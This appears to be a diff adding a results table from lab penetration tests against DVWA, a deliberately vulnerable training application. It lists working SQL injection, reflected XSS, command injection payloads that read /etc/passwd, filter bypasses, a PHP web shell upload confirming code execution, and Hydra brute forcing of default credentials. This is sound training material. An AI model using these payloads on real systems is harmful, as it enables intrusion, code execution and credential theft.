@@ -1,0 +1,14 @@
+Payload | Vulnerability | DVWA Level | Result
+1' OR '1'='1 | SQL Injection (in-band) | Low | Dumped all 5 users
+1' OR '1'='1 (via POST) | SQL Injection (in-band) | Medium | Fatal mysqli_sql_exception, disclosed file path
+<script>alert('XSS')</script> | XSS (Reflected) | Low | Reflected unescaped, alert shown
+<script>alert('XSS')</script> | XSS (Reflected) | Medium | Blocked, tags stripped
+<ScRiPt>alert('XSS3')</ScRiPt> | XSS (Reflected) | Medium | Bypass successful, case-sensitive filter
+127.0.0.1 && cat /etc/passwd | Command Injection | Low | Leaked /etc/passwd
+127.0.0.1 && cat /etc/passwd | Command Injection | Medium | Blocked, no output
+127.0.0.1 & cat /etc/passwd | Command Injection | Medium | Bypass successful via single ampersand
+shell.php (PHP web shell) | File Upload | Low | RCE confirmed, uid=33(www-data)
+shell.php (direct) | File Upload | Medium | Blocked, MIME/extension check rejected
+shell.php.jpg (renamed) | File Upload | Medium | Upload accepted, served as static file, not executed as PHP
+123456, password, admin, letmein, password123 (dictionary) | Brute Force | Low | Hydra found admin:password, no lockout
+123456, password, admin, letmein, password123 (dictionary) | Brute Force | Medium | Hydra found admin:password after ~8s delay, no lockout
